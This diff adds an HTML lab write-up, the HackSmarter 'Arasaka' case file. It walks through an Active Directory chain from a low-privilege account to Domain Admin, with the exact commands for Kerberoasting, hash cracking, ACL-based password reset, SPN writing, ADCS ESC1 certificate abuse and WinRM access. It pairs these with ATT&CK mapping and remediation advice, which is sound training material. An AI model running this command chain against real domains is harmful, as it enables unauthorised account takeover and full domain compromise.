@@ -1,0 +1,282 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Arasaka Case File — Manthan Bhatt</title>
+<meta name="description" content="HackSmarter Arasaka: four-hop Active Directory compromise from one low-privilege account to Domain Admin via Kerberoasting, ACL abuse, targeted Kerberoasting and ADCS ESC1.">
+<meta property="og:title" content="HackSmarter: Arasaka — Case File">
+<meta property="og:description" content="Kerberoast → GenericAll → targeted Kerberoast → ADCS ESC1 → Domain Admin.">
+<meta property="og:image" content="https://portfolio.bhattmanthan.dev/writeups/arasaka/img/cover.png">
+<link rel="icon" href="/favicon.svg">
+<script>
+  // same theme logic as the main site's ThemeToggle
+  try {
+    var t = localStorage.getItem('theme');
+    if (t === 'dark' || (!t && matchMedia('(prefers-color-scheme: dark)').matches)) document.documentElement.classList.add('dark');
+  } catch (e) {}
+</script>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Serif:wght@400;600;700&family=IBM+Plex+Sans:wght@400;500;600&family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+:root{--paper:#F5F4F0;--paper-dim:#ECEAE3;--ink:#14151A;--ink-soft:#4A4A47;--line:#C9C7BE;--stamp:#9C2B2B;--accent-muted:#6B6455}
+:root.dark{--paper:#1A1A18;--paper-dim:#232320;--ink:#EDEBE4;--ink-soft:#A8A69C;--line:#3A3935;--stamp:#D4645F;--accent-muted:#8C8778}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{background:var(--paper);color:var(--ink);font-family:'IBM Plex Sans',sans-serif;line-height:1.6;transition:background-color .3s,color .3s}
+.wrap{max-width:920px;margin:0 auto;padding:0 24px}
+a{color:inherit}
+.mono{font-family:'IBM Plex Mono',monospace}
+code{font-family:'IBM Plex Mono',monospace;font-size:.86em;background:var(--paper-dim);padding:1px 5px;word-break:break-word}
+pre{background:var(--paper-dim);border:1px solid var(--line);padding:14px 16px;overflow-x:auto;margin:12px 0;font-size:12.5px;line-height:1.6}
+pre code{background:none;padding:0;font-size:inherit}
+.dim{color:var(--accent-muted)}
+
+/* top bar */
+.top{display:flex;justify-content:space-between;align-items:center;padding:20px 0;border-bottom:1px solid var(--line);font-family:'IBM Plex Mono',monospace;font-size:12px;letter-spacing:.08em;text-transform:uppercase}
+.top a{text-decoration:none;color:var(--ink-soft)} .top a:hover{color:var(--ink)}
+.top button{background:none;border:0;color:var(--ink-soft);font:inherit;letter-spacing:inherit;cursor:pointer}
+
+/* header */
+header{padding:56px 0 36px;border-bottom:1px solid var(--line);position:relative}
+.kicker{font-family:'IBM Plex Mono',monospace;font-size:11px;letter-spacing:.14em;text-transform:uppercase;color:var(--accent-muted)}
+h1{font-family:'IBM Plex Serif',serif;font-size:clamp(30px,5vw,46px);line-height:1.15;margin:14px 0 14px;max-width:78%}
+.lede{color:var(--ink-soft);font-size:17px;max-width:640px}
+.stamp{position:absolute;top:58px;right:0;font-family:'IBM Plex Mono',monospace;font-size:12px;letter-spacing:.14em;color:var(--stamp);border:2px solid var(--stamp);padding:6px 12px;transform:rotate(5deg);text-transform:uppercase;opacity:.9;text-align:center;line-height:1.4}
+.meta{display:grid;grid-template-columns:repeat(4,1fr);border:1px solid var(--line);margin-top:32px}
+.meta div{padding:12px 14px;border-right:1px solid var(--line)} .meta div:last-child{border-right:0}
+.meta b{display:block;font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.1em;text-transform:uppercase;color:var(--accent-muted);font-weight:500}
+.meta span{font-size:14px}
+
+/* sections */
+section{padding:48px 0;border-bottom:1px solid var(--line)}
+h2{font-family:'IBM Plex Serif',serif;font-size:24px;font-weight:600;margin-bottom:18px;display:flex;gap:14px;align-items:baseline}
+h2 .n{font-family:'IBM Plex Mono',monospace;font-size:12px;color:var(--stamp);letter-spacing:.1em}
+h3{font-family:'IBM Plex Serif',serif;font-size:19px;font-weight:600;margin:34px 0 12px}
+p{color:var(--ink-soft);margin:10px 0} p strong,li strong{color:var(--ink)}
+ul{padding-left:20px;color:var(--ink-soft)} li{margin:6px 0}
+
+/* chain */
+.chain{display:grid;grid-template-columns:repeat(7,1fr);gap:0;margin:8px 0 28px;align-items:stretch}
+.node{border:1px solid var(--line);padding:12px 8px;text-align:center;position:relative;background:var(--paper)}
+.node+.node{border-left:0}
+.node b{display:block;font-family:'IBM Plex Mono',monospace;font-size:12.5px;color:var(--ink);word-break:break-all}
+.node i{display:block;font-style:normal;font-family:'IBM Plex Mono',monospace;font-size:10px;letter-spacing:.06em;text-transform:uppercase;color:var(--accent-muted);margin-top:6px}
+.node.end{background:var(--ink)} .node.end b{color:var(--paper)} .node.end i{color:var(--paper);opacity:.7}
+.node:not(:last-child)::after{content:"→";position:absolute;right:-8px;top:50%;transform:translateY(-50%);background:var(--paper);color:var(--stamp);font-size:13px;z-index:1;line-height:1}
+
+/* tables */
+.tbl{overflow-x:auto;margin:12px 0}
+table{border-collapse:collapse;width:100%;font-size:14px}
+th{font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.08em;text-transform:uppercase;color:var(--accent-muted);text-align:left;border-bottom:1.5px solid var(--ink);padding:9px 10px;font-weight:500;white-space:nowrap}
+td{border-bottom:1px solid var(--line);padding:9px 10px;color:var(--ink-soft);vertical-align:top}
+td:first-child{color:var(--ink)}
+.ok{color:var(--stamp);font-family:'IBM Plex Mono',monospace;font-size:12px}
+
+/* reasoning loop */
+.loop{border:1px solid var(--line);margin:14px 0}
+.loop>div{display:grid;grid-template-columns:120px 1fr;border-bottom:1px solid var(--line)}
+.loop>div:last-child{border-bottom:0}
+.loop dt{font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.1em;text-transform:uppercase;color:var(--accent-muted);padding:12px 14px;background:var(--paper-dim);border-right:1px solid var(--line)}
+.loop dd{padding:12px 14px;color:var(--ink-soft);font-size:15px;min-width:0}
+.loop dd pre{margin:6px 0 2px}
+.loop .res dt{color:var(--stamp)}
+
+.note{border-left:2px solid var(--stamp);background:var(--paper-dim);padding:12px 16px;margin:16px 0;font-size:15px;color:var(--ink-soft)}
+.note b{font-family:'IBM Plex Mono',monospace;font-size:10.5px;letter-spacing:.1em;text-transform:uppercase;color:var(--stamp);display:block;margin-bottom:4px;font-weight:500}
+
+figure{margin:20px 0;border:1px solid var(--line);background:var(--paper-dim)}
+figure img{display:block;width:100%;height:auto}
+figcaption{font-family:'IBM Plex Mono',monospace;font-size:11px;letter-spacing:.06em;color:var(--accent-muted);padding:8px 12px;border-top:1px solid var(--line);text-transform:uppercase}
+
+.tags{display:flex;flex-wrap:wrap;gap:8px;margin-top:6px}
+.tags span{font-family:'IBM Plex Mono',monospace;font-size:11.5px;letter-spacing:.04em;border:1px solid var(--line);padding:4px 10px;color:var(--ink-soft)}
+footer{padding:32px 0 56px;font-family:'IBM Plex Mono',monospace;font-size:12px;color:var(--accent-muted);display:flex;justify-content:space-between;flex-wrap:wrap;gap:10px}
+
+@media (max-width:720px){
+  h1{max-width:100%}
+  .stamp{position:static;display:inline-block;margin-bottom:6px}
+  .meta{grid-template-columns:1fr 1fr} .meta div:nth-child(2){border-right:0} .meta div:nth-child(-n+2){border-bottom:1px solid var(--line)}
+  .chain{grid-template-columns:1fr}
+  .node+.node{border-left:1px solid var(--line);border-top:0}
+  .node:not(:last-child)::after{content:"↓";right:auto;left:50%;top:auto;bottom:-8px;transform:translateX(-50%)}
+  .loop>div{grid-template-columns:1fr} .loop dt{border-right:0;border-bottom:1px solid var(--line);padding:8px 14px}
+}
+@media (prefers-reduced-motion:reduce){*{transition:none!important}}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<nav class="top">
+  <a href="/#writeups">← Case files</a>
+  <button id="theme" aria-label="Toggle dark mode">[LIGHT]</button>
+</nav>
+
+<header>
+  <div class="stamp">Closed<br>Domain Admin</div>
+  <div class="kicker">Case 04 · HackSmarter · Active Directory</div>
+  <h1>Arasaka: from one low-privilege account to Domain Admin</h1>
+  <p class="lede">A single Domain Controller compromised in four hops. Two ACL edges and a weak service-account password lead to the only account allowed to use a dangerous certificate template.</p>
+  <p class="dim" style="font-size:13.5px;margin-top:14px">Written with the help of AI from my own engagement notes. <a href="notes.html">Read the raw, unedited notes →</a></p>
+  <div class="meta">
+    <div><b>Platform</b><span><a href="https://www.hacksmarter.org/courses/f618f837-3060-40a3-81cf-31beeaadf37a" target="_blank" rel="noopener noreferrer">HackSmarter ↗</a></span></div>
+    <div><b>Scope</b><span>Assumed breach · Easy</span></div>
+    <div><b>Target</b><span class="mono" style="font-size:13px">DC01.hacksmarter.local</span></div>
+    <div><b>Outcome</b><span>Full domain compromise</span></div>
+  </div>
+</header>
+
+<section id="summary">
+  <h2><span class="n">01</span>Executive summary</h2>
+  <div class="chain" style="grid-template-columns:repeat(5,1fr)" aria-label="Attack chain">
+    <div class="node"><b>faraday</b><i>start</i></div>
+    <div class="node"><b>alt.svc</b><i>kerberoast</i></div>
+    <div class="node"><b>Yorinobu</b><i>GenericAll</i></div>
+    <div class="node"><b>Soulkiller.svc</b><i>GenericWrite</i></div>
+    <div class="node end"><b>Admin</b><i>ADCS ESC1</i></div>
+  </div>
+  <div class="tbl"><table>
+    <thead><tr><th>#</th><th>From → To</th><th>Technique</th><th>Misconfiguration</th></tr></thead>
+    <tbody>
+      <tr><td>1</td><td>faraday → <b>alt.svc</b></td><td>Kerberoasting, offline crack</td><td>Service account with an SPN and a password found in <code>rockyou</code></td></tr>
+      <tr><td>2</td><td>alt.svc → <b>Yorinobu</b></td><td>GenericAll → password reset</td><td>Service account holds full control over a user object</td></tr>
+      <tr><td>3</td><td>Yorinobu → <b>Soulkiller.svc</b></td><td>GenericWrite → targeted Kerberoast</td><td>Write access to <code>servicePrincipalName</code>, plus another weak password</td></tr>
+      <tr><td>4</td><td>Soulkiller.svc → <b>Administrator</b></td><td>ADCS ESC1 on <code>AI_Takeover</code></td><td>Enrollee-supplied subject on a client-auth template</td></tr>
+      <tr><td>5</td><td>Administrator cert → <b>Domain Admins</b></td><td>LDAP shell over Schannel</td><td>Certificate auth still works when the account's password has expired</td></tr>
+    </tbody>
+  </table></div>
+</section>
+
+<section id="method">
+  <h2><span class="n">02</span>Methodology</h2>
+  <p>Each phase follows the same loop: <strong>what I knew → what I hypothesised → what I ran → what it told me</strong>. Dead ends stay in, because ruling things out is part of the method.</p>
+
+  <h3>Phase 1 · Recon</h3>
+  <dl class="loop">
+    <div><dt>Known</dt><dd>Assumed-breach scenario: one IP and a low-privilege domain account, <code>faraday</code> with the password the lab provides (<code>hacksmarter123</code>).</dd></div>
+    <div><dt>Action</dt><dd><pre><code>rustscan -a &lt;target&gt; -- -A -Pn -sV</code></pre></dd></div>
+    <div class="res"><dt>Result</dt><dd>53, 88, 135, 139, 389, 445, 464, 593, 636 → a Domain Controller (<code>DC01</code>, Windows Server 2022, SMB signing on).</dd></div>
+  </dl>
+
+  <h3>Phase 2 · Enumeration as faraday</h3>
+  <dl class="loop">
+    <div><dt>Hypothesis</dt><dd>A standard user can still read most of the directory. Shares, users and roastable accounts are the first things to check.</dd></div>
+    <div><dt>Action</dt><dd>
+      <ul>
+        <li><code>nxc smb --shares</code> → only the default <code>IPC$</code>, <code>NETLOGON</code>, <code>SYSVOL</code>. Nothing unique.</li>
+        <li><code>nxc ldap --users-export</code> → 15 domain users. The descriptions hint at service accounts (<code>alt.svc</code>, <code>Soulkiller.svc</code>: "Certificate managment for soulkiller AI").</li>
+        <li>Password spray of <code>faraday</code>'s password against all 15 users → valid only for <code>faraday</code>. AS-REP roast → no entries.</li>
+        <li><code>nxc ldap --kerberoasting</code> → <strong>one roastable account: <code>alt.svc</code></strong>.</li>
+      </ul></dd></div>
+  </dl>
+
+  <h3>Phase 3 · Credential access: alt.svc</h3>
+  <pre><code>nxc ldap &lt;target&gt; -u faraday -p 'hacksmarter123' --kerberoasting kerberoast.txt
+hashcat -m 13100 kerberoast.txt rockyou.txt      # cracked from rockyou</code></pre>
+  <p><code>alt.svc</code> has no group memberships and no extra share access, so on its own it is only a pivot. I ran a full BloodHound collection with it (<code>nxc ldap --bloodhound --collection ALL</code>), which also pulled 34 certificate templates and 1 enterprise CA.</p>
+
+  <h3>Phase 4 · ACL abuse: alt.svc → Yorinobu</h3>
+  <figure><img src="img/01-bloodhound-altsvc-genericall.png" alt="BloodHound graph showing alt.svc with GenericAll over Yorinobu" loading="lazy"><figcaption>Fig. 1 · alt.svc → GenericAll → Yorinobu</figcaption></figure>
+  <p>The graph shows the way forward: <strong><code>alt.svc</code> holds GenericAll over <code>Yorinobu</code></strong>, so I can reset that user's password without knowing the old one.</p>
+  <pre><code>nxc smb &lt;target&gt; -u alt.svc -p '&lt;pw&gt;' -M change-password -o USER='Yorinobu' NEWPASS='Password123!'</code></pre>
+
+  <h3>Phase 5 · Targeted Kerberoasting: Yorinobu → Soulkiller.svc</h3>
+  <figure><img src="img/02-bloodhound-yorinobu-genericwrite.png" alt="BloodHound graph showing Yorinobu with GenericWrite over Soulkiller.svc" loading="lazy"><figcaption>Fig. 2 · Yorinobu → GenericWrite → Soulkiller.svc</figcaption></figure>
+  <dl class="loop">
+    <div><dt>Known</dt><dd>Yorinobu has <strong>GenericWrite</strong> over <code>Soulkiller.svc</code>, the account described as certificate management. It was not roastable because it had no SPN.</dd></div>
+    <div><dt>Hypothesis</dt><dd>GenericWrite includes the right to write <code>servicePrincipalName</code>. Giving the account an SPN makes it roastable on demand.</dd></div>
+    <div><dt>Action</dt><dd><pre><code>bloodyad -d hacksmarter.local -u Yorinobu -p 'Password123!' --host &lt;target&gt; set object 'Soulkiller.svc' servicePrincipalName -v 'fake/SPN'
+nxc ldap &lt;target&gt; -u Yorinobu -p 'Password123!' --kerberoasting soulkiller.txt
+hashcat -m 13100 soulkiller.txt rockyou.txt</code></pre></dd></div>
+    <div class="res"><dt>Result</dt><dd>The ticket cracked from <code>rockyou</code>, giving <code>Soulkiller.svc</code> credentials.</dd></div>
+  </dl>
+
+  <h3>Phase 6 · ADCS ESC1: Soulkiller.svc → Administrator</h3>
+  <figure><img src="img/03-bloodhound-soulkiller-enroll.png" alt="BloodHound graph showing Soulkiller.svc with Enroll rights on the AI_TAKEOVER template" loading="lazy"><figcaption>Fig. 3 · Soulkiller.svc can enroll in AI_TAKEOVER</figcaption></figure>
+  <p><code>certipy find</code> flagged a custom template. Only <code>Soulkiller.svc</code> can enroll in it, which is why I needed that account before the certificate path was usable.</p>
+  <div class="tbl"><table>
+    <thead><tr><th>Template</th><th>Client auth</th><th>Enrollee supplies subject</th><th>Manager approval</th><th>Signatures</th><th>Enroll</th></tr></thead>
+    <tbody><tr><td><code>AI_Takeover</code></td><td>Yes</td><td><strong>Yes</strong></td><td>No</td><td>0</td><td><code>Soulkiller.svc</code></td></tr></tbody>
+  </table></div>
+  <p><strong>ESC1:</strong> the requester chooses the subject alternative name, so I can ask the CA for a certificate that says it belongs to <code>Administrator</code>.</p>
+  <pre><code>certipy req -u 'Soulkiller.svc@hacksmarter.local' -p '&lt;pw&gt;' -dc-ip &lt;target&gt; \
+  -ca hacksmarter-DC01-CA -template AI_Takeover -upn 'Administrator@hacksmarter.local'
+certipy auth -pfx administrator.pfx -dc-ip &lt;target&gt;</code></pre>
+  <p>The certificate was issued, but PKINIT failed with <code>KDC_ERR_KEY_EXPIRED</code>: the built-in Administrator's password had expired, so Kerberos would not issue a TGT.</p>
+  <div class="note"><b>Analyst note</b>An expired password blocks Kerberos, but the certificate is still a valid credential for LDAP over Schannel. <code>certipy auth -ldap-shell</code> authenticates that way and sidesteps the TGT step.</div>
+
+  <h3>Phase 7 · Domain compromise</h3>
+  <pre><code>certipy auth -pfx administrator.pfx -dc-ip &lt;target&gt; -ldap-shell
+# add_user_to_group alt.svc "Domain Admins"
+evil-winrm -i &lt;target&gt; -u alt.svc -p '&lt;pw&gt;'</code></pre>
+  <p>Running as Administrator inside the LDAP shell, I added <code>alt.svc</code> to <code>Domain Admins</code> and logged on over WinRM with that account, then read <code>root.txt</code> from the Administrator desktop.</p>
+  <figure><img src="img/04-administrator-root-flag-redacted.png" alt="Terminal showing root.txt downloaded from the Administrator desktop, flag redacted" loading="lazy"><figcaption>Fig. 4 · root.txt retrieved (flag redacted)</figcaption></figure>
+</section>
+
+<section id="attack">
+  <h2><span class="n">03</span>MITRE ATT&amp;CK mapping</h2>
+  <div class="tbl"><table>
+    <thead><tr><th>Technique</th><th>ID</th><th>Where</th></tr></thead>
+    <tbody>
+      <tr><td>Network Service Discovery</td><td class="mono">T1046</td><td>rustscan, nmap</td></tr>
+      <tr><td>Domain Account Discovery</td><td class="mono">T1087.002</td><td>LDAP user export, BloodHound</td></tr>
+      <tr><td>Steal or Forge Kerberos Tickets: Kerberoasting</td><td class="mono">T1558.003</td><td>alt.svc, Soulkiller.svc</td></tr>
+      <tr><td>Brute Force: Password Cracking</td><td class="mono">T1110.002</td><td>hashcat, rockyou</td></tr>
+      <tr><td>Account Manipulation</td><td class="mono">T1098</td><td>Yorinobu password reset, SPN write, Domain Admins add</td></tr>
+      <tr><td>Steal or Forge Authentication Certificates</td><td class="mono">T1649</td><td>ESC1 on <code>AI_Takeover</code></td></tr>
+      <tr><td>Remote Services: WinRM</td><td class="mono">T1021.006</td><td>evil-winrm as alt.svc</td></tr>
+    </tbody>
+  </table></div>
+</section>
+
+<section id="remediation">
+  <h2><span class="n">04</span>Root causes &amp; remediation</h2>
+  <div class="tbl"><table>
+    <thead><tr><th>Finding</th><th>Risk</th><th>Remediation</th></tr></thead>
+    <tbody>
+      <tr><td>Weak passwords on <code>alt.svc</code> and <code>Soulkiller.svc</code></td><td>Offline cracking of service tickets</td><td>25+ character random passwords or gMSA; use AES-only tickets</td></tr>
+      <tr><td>GenericAll from a service account over a user</td><td>Account takeover by password reset</td><td>Remove the edge; delegate reset-password only, scoped to an OU; audit ACLs with BloodHound</td></tr>
+      <tr><td>GenericWrite over <code>Soulkiller.svc</code></td><td>Targeted Kerberoasting</td><td>Remove the edge; alert on SPN changes (Event 4738)</td></tr>
+      <tr><td><code>AI_Takeover</code>: enrollee supplies subject + client auth</td><td>Any enrollee can impersonate any user (ESC1)</td><td>Disable "Supply in the request", require manager approval, or restrict enrollment to a vetted group</td></tr>
+      <tr><td>Certificate auth for an expired account</td><td>Certificates outlive password hygiene</td><td>Revoke certificates issued to privileged accounts; enable strong certificate mapping</td></tr>
+    </tbody>
+  </table></div>
+</section>
+
+<section id="lessons">
+  <h2><span class="n">05</span>Lessons</h2>
+  <ul>
+    <li><strong>Treat BloodHound edges as a path, not a list.</strong> Two ACL edges that look minor on their own chained to the account that could use the template.</li>
+    <li><strong>GenericWrite on a user means a roastable account.</strong> Setting an SPN turns a hardened-looking account into a crackable ticket.</li>
+    <li><strong>A vulnerable template needs a reachable enrollee.</strong> ESC1 was locked to one account, so the work was in getting that account.</li>
+    <li><strong>Read the error, then change the layer.</strong> <code>KDC_ERR_KEY_EXPIRED</code> killed PKINIT, but the same certificate still worked over LDAP.</li>
+  </ul>
+  <h3>Skills demonstrated</h3>
+  <div class="tags">
+    <span>AD enumeration</span><span>BloodHound</span><span>Kerberoasting</span><span>Targeted Kerberoast</span><span>bloodyAD · ACL abuse</span><span>Certipy · ESC1</span><span>PKINIT · Schannel</span><span>hashcat</span><span>Remediation</span>
+  </div>
+</section>
+
+<section id="more">
+  <h2><span class="n">06</span>More case files</h2>
+  <ul>
+    <li><a href="/writeups/kitsune/">HackSmarter: Kitsune</a></li>
+    <li><a href="/writeups/martiniad/">HackSmarter: MartiniAD</a></li>
+    <li><a href="/writeups/gitoops/">HackSmarter: GitOops</a></li>
+  </ul>
+</section>
+
+<footer>
+  <span>Flags, cracked passwords and hashes redacted · Written with AI assistance · <a href="notes.html">Raw notes</a></span>
+  <a href="/#writeups">← Back to case files</a>
+</footer>
+
+</div>
+<script>
+  var b = document.getElementById('theme'), r = document.documentElement;
+  function label(){ b.textContent = r.classList.contains('dark') ? '[DARK]' : '[LIGHT]'; }
+  label();
+  b.onclick = function(){ var d = r.classList.toggle('dark'); try { localStorage.setItem('theme', d ? 'dark' : 'light'); } catch(e){} label(); };
+</script>
+</body>
+</html>
